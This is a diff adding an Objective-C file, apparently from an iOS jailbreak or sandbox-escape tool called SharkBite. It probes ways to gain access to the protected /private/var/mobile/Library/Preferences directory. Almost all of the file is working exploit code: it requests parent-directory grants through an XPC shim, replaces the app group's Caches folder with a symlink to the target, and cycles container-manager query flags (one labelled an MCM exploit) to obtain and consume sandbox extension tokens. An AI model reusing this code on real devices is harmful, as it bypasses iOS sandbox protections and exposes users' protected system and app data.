@@ -1,0 +1,276 @@
+#import "SharkBite.h"
+#import "Hotd0gShim.h"
+#import "worse_query.h"
+
+#import <Foundation/Foundation.h>
+#import <dlfcn.h>
+#import <xpc/xpc.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+#include <unistd.h>
+
+static void SBLog(NSString *fmt, ...) {
+    va_list ap; va_start(ap, fmt);
+    NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    NSLog(@"[SharkBite] %@", line);
+}
+
+static BOOL SBCanOpenDir(NSString *path, int *outErrno) {
+    int fd = open(path.fileSystemRepresentation, O_RDONLY | O_DIRECTORY);
+    if (fd >= 0) { close(fd); return YES; }
+    if (outErrno) *outErrno = errno;
+    return NO;
+}
+
+static NSString *SBErrString(NSString *path) {
+    int e = 0;
+    if (SBCanOpenDir(path, &e)) return @"open=OK";
+    return [NSString stringWithFormat:@"open=ERR(%d %s)", e, strerror(e)];
+}
+
+static NSArray<NSString *> *SBParentCandidates(NSString *targetDir) {
+    if ([targetDir hasPrefix:@"/private/var/mobile/Library"]) {
+        return @[@"/private/var/mobile/Library", @"/private/var/mobile", @"/private/var"];
+    }
+    if ([targetDir hasPrefix:@"/private/var/Managed Preferences"]) {
+        return @[@"/private/var/mobile", @"/private/var"];
+    }
+    NSMutableArray *out = [NSMutableArray array];
+    NSString *cur = [targetDir stringByDeletingLastPathComponent];
+    for (int i = 0; i < 3 && cur.length > 1; i++) {
+        [out addObject:cur];
+        cur = [cur stringByDeletingLastPathComponent];
+    }
+    return out;
+}
+
+BOOL sharkbiteTryParentGrant(NSString *targetDir, NSString **outMethod) {
+    NSDictionary *conn = hd_connect();
+    if (![conn[@"ok"] boolValue]) {
+        SBLog(@"parent grant: connect failed: %@", conn[@"detail"] ?: conn[@"error"] ?: @"?");
+        return NO;
+    }
+    for (NSString *parent in SBParentCandidates(targetDir)) {
+        NSDictionary *r = hd_photos_grant(parent) ?: @{};
+        BOOL ok = [r[@"ok"] boolValue];
+        int e = 0;
+        BOOL dirOpen = SBCanOpenDir(targetDir, &e);
+        BOOL writable = access(targetDir.fileSystemRepresentation, W_OK) == 0;
+        SBLog(@"parent grant %@ -> ok=%d token=%@ | target %@ dirOpen=%d(err=%d) W_OK=%d",
+              parent, ok, r[@"tokenClass"] ?: @"none", targetDir, dirOpen, e, writable);
+        if (ok && (dirOpen || writable)) {
+            if (outMethod) *outMethod = [@"hotd0g/parent:" stringByAppendingString:parent];
+            return YES;
+        }
+    }
+    return NO;
+}
+
+NSDictionary *sharkbiteProbeParentGrants(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSDictionary *conn = hd_connect() ?: @{};
+    BOOL connected = [conn[@"ok"] boolValue];
+    [lines addObject:[NSString stringWithFormat:@"XPC connect: %@ (%@)",
+                      connected ? @"OK" : @"FAIL", conn[@"error"] ?: conn[@"control"] ?: @"?"]];
+    SBLog(@"probe start: XPC %@ detail=%@", connected ? @"OK" : @"FAIL", conn[@"detail"] ?: @"");
+
+    NSString *targetDir = @"/private/var/mobile/Library/Preferences";
+    NSString *targetFile = [targetDir stringByAppendingPathComponent:@"com.apple.UIKit.plist"];
+    BOOL anyAccess = NO;
+
+    NSArray<NSString *> *roots = @[@"/private/var/mobile/Library", @"/private/var/mobile", @"/private/var"];
+    for (NSString *root in roots) {
+        NSDictionary *r = hd_photos_grant(root) ?: @{};
+        BOOL ok = [r[@"ok"] boolValue];
+        NSString *err = r[@"error"] ?: r[@"detail"] ?: r[@"state"] ?: @"";
+        int e = 0;
+        BOOL dirOpen = SBCanOpenDir(targetDir, &e);
+        BOOL rOK = access(targetFile.fileSystemRepresentation, R_OK) == 0;
+        BOOL wOK = access(targetFile.fileSystemRepresentation, W_OK) == 0;
+        if (dirOpen || rOK || wOK) anyAccess = YES;
+        NSString *line = [NSString stringWithFormat:@"root %@: ok=%@ token=%@ resolved=%@ | Prefs open=%d(%d) fileR=%d fileW=%d %@",
+                          root, ok ? @"YES" : @"NO", r[@"tokenClass"] ?: @"none",
+                          r[@"standardizedResolvedPath"] ?: @"?",
+                          dirOpen, e, rOK, wOK, ok ? @"" : [NSString stringWithFormat:@"err=%@", err]];
+        [lines addObject:line];
+        SBLog(@"%@", line);
+    }
+    // Also try opening the target directory and listing a few entries as a direct test.
+    int e = 0;
+    BOOL dirOpen = SBCanOpenDir(targetDir, &e);
+    [lines addObject:[NSString stringWithFormat:@"Preferences dir: %@", dirOpen ? @"OPEN" : [NSString stringWithFormat:@"DENIED (errno %d)", e]]];
+    SBLog(@"probe result: anyAccess=%d %@", anyAccess, dirOpen ? @"dirOpen" : @"dirDenied");
+    return @{ @"ok": @(anyAccess), @"lines": lines };
+}
+
+// MARK: - MCM flag/part variants
+
+typedef void *(*SBQueryCreate)(void);
+typedef void (*SBQuerySetClass)(void *, uint64_t);
+typedef void (*SBQuerySetGroups)(void *, xpc_object_t);
+typedef void (*SBQuerySetFlags)(void *, uint64_t);
+typedef void (*SBQuerySetPart)(void *, uint64_t);
+typedef void *(*SBQueryGetResult)(void *);
+typedef void (*SBQueryFree)(void *);
+typedef char *(*SBCopyToken)(void *);
+typedef int64_t (*SBConsume)(const char *);
+typedef int (*SBRelease)(int64_t);
+
+static NSString *SBResolvedGroup(void) {
+    NSString *raw = worse_query_get_app_group();
+    if (raw.length) {
+        return [raw containsString:@"/"] ? (raw.lastPathComponent ?: @"group.io.kitik.worsequery") : raw;
+    }
+    return @"group.io.kitik.worsequery";
+}
+
+
+static void *SBGetResultBounded(SBQueryGetResult fn, void *q, int seconds, BOOL *blocked) {
+    __block void *res = NULL;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        res = fn(q);
+        dispatch_semaphore_signal(sem);
+    });
+    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)seconds * NSEC_PER_SEC)) != 0) {
+        if (blocked) *blocked = YES;
+        return NULL;
+    }
+    return res;
+}
+
+NSDictionary *sharkbiteProbeMCMVariants(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSString *group = SBResolvedGroup();
+    NSString *targetDir = @"/private/var/mobile/Library/Preferences";
+    [lines addObject:[NSString stringWithFormat:@"group: %@", group]];
+    SBLog(@"MCM probe start group=%@ target=%@", group, targetDir);
+
+    NSURL *groupRoot = [NSFileManager.defaultManager containerURLForSecurityApplicationGroupIdentifier:group];
+    if (!groupRoot) {
+        [lines addObject:@"app group container not accessible"];
+        SBLog(@"MCM probe: no app group container URL");
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+    NSString *caches = [[groupRoot.path stringByAppendingPathComponent:@"Library"] stringByAppendingPathComponent:@"Caches"];
+    NSString *backup = [caches stringByAppendingFormat:@".sharkbite-backup-%d", getpid()];
+    NSFileManager *fm = NSFileManager.defaultManager;
+
+    void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+    if (!mgr) {
+        [lines addObject:@"libsystem_containermanager unavailable"];
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+    SBQueryCreate qCreate = (SBQueryCreate)dlsym(mgr, "container_query_create");
+    SBQuerySetClass qSetClass = (SBQuerySetClass)dlsym(mgr, "container_query_set_class");
+    SBQuerySetGroups qSetGroups = (SBQuerySetGroups)dlsym(mgr, "container_query_set_group_identifiers");
+    SBQuerySetFlags qSetFlags = (SBQuerySetFlags)dlsym(mgr, "container_query_operation_set_flags");
+    SBQuerySetPart qSetPart = (SBQuerySetPart)dlsym(mgr, "container_query_operation_set_part");
+    SBQueryGetResult qGetResult = (SBQueryGetResult)dlsym(mgr, "container_query_get_single_result");
+    SBQueryFree qFree = (SBQueryFree)dlsym(mgr, "container_query_free");
+    SBCopyToken qCopyToken = (SBCopyToken)dlsym(mgr, "container_copy_sandbox_token");
+    SBConsume sConsume = (SBConsume)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    SBRelease sRelease = (SBRelease)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
+    if (!qCreate || !qSetClass || !qSetGroups || !qSetFlags || !qSetPart || !qGetResult ||
+        !qFree || !qCopyToken || !sConsume) {
+        [lines addObject:@"container manager symbols missing"];
+        dlclose(mgr);
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+
+    // Swap Caches -> target directory while probing; restore at the end.
+    struct stat st;
+    BOOL hadCaches = lstat(caches.fileSystemRepresentation, &st) == 0;
+    if (hadCaches && !(st.st_mode & S_IFLNK)) {
+        [fm removeItemAtPath:backup error:NULL];
+        if (![fm moveItemAtPath:caches toPath:backup error:NULL]) {
+            [lines addObject:@"could not move Library/Caches aside"];
+            dlclose(mgr);
+            return @{ @"ok": @NO, @"lines": lines };
+        }
+    } else if (hadCaches) {
+        unlink(caches.fileSystemRepresentation);
+    }
+    [fm createDirectoryAtPath:[caches stringByDeletingLastPathComponent] withIntermediateDirectories:YES attributes:nil error:NULL];
+    BOOL linked = symlink(targetDir.fileSystemRepresentation, caches.fileSystemRepresentation) == 0;
+    if (!linked) {
+        [lines addObject:[NSString stringWithFormat:@"symlink failed errno=%d", errno]];
+        if (hadCaches) [fm moveItemAtPath:backup toPath:caches error:NULL];
+        dlclose(mgr);
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+
+    NSArray<NSNumber *> *parts = @[@1, @2, @3, @4, @5];
+    NSArray<NSNumber *> *flags = @[
+        @0x0000008000000000ULL, // worse_query default
+        @0x0000000800000000ULL, // worse_query alt
+        @0x0000008100000000ULL, // Samae MCMExploit
+        @0x00000080000000000ULL,
+        @0x0000000000000000ULL,
+    ];
+    int successCount = 0;
+    int tokenNullCount = 0;
+    int noResultCount = 0;
+    for (NSNumber *partN in parts) {
+        for (NSNumber *flagN in flags) {
+            uint64_t part = partN.unsignedLongLongValue;
+            uint64_t flag = flagN.unsignedLongLongValue;
+            void *q = qCreate();
+            if (!q) continue;
+            qSetClass(q, 7);
+            xpc_object_t ident = xpc_string_create(group.UTF8String);
+            qSetGroups(q, ident);
+            qSetPart(q, part);
+            qSetFlags(q, flag);
+            BOOL blocked = NO;
+            void *res = SBGetResultBounded(qGetResult, q, 3, &blocked);
+            if (blocked) {
+                NSString *line = [NSString stringWithFormat:@"part=%llu flags=0x%llx -> BLOCKED >3s", part, flag];
+                [lines addObject:line];
+                SBLog(@"MCM %@", line);
+                continue;
+            }
+            BOOL gotToken = NO;
+            BOOL accessOK = NO;
+            if (res) {
+                char *tok = qCopyToken(res);
+                if (tok) {
+                    int64_t handle = sConsume(tok);
+                    free(tok);
+                    if (handle >= 0) {
+                        gotToken = YES;
+                        int e = 0;
+                        accessOK = SBCanOpenDir(targetDir, &e);
+                        if (accessOK) successCount++;
+                        if (sRelease) sRelease(handle);
+                    }
+                } else {
+                    tokenNullCount++;
+                }
+            } else {
+                noResultCount++;
+            }
+            if (gotToken || accessOK) {
+                NSString *line = [NSString stringWithFormat:@"part=%llu flags=0x%llx -> token=%@ access=%d",
+                                  part, flag, gotToken ? @"YES" : @"NO", accessOK];
+                [lines addObject:line];
+                SBLog(@"MCM %@", line);
+            }
+            if (ident) xpc_release(ident);
+            qFree(q);
+        }
+    }
+
+    // restore Caches
+    unlink(caches.fileSystemRepresentation);
+    if (hadCaches) [fm moveItemAtPath:backup toPath:caches error:NULL];
+    else [fm createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:NULL];
+
+    NSString *summary = [NSString stringWithFormat:@"done: success=%d tokenNull=%d noResult=%d", successCount, tokenNullCount, noResultCount];
+    [lines addObject:summary];
+    SBLog(@"MCM probe %@", summary);
+    dlclose(mgr);
+    return @{ @"ok": @(successCount > 0), @"lines": lines };
+}
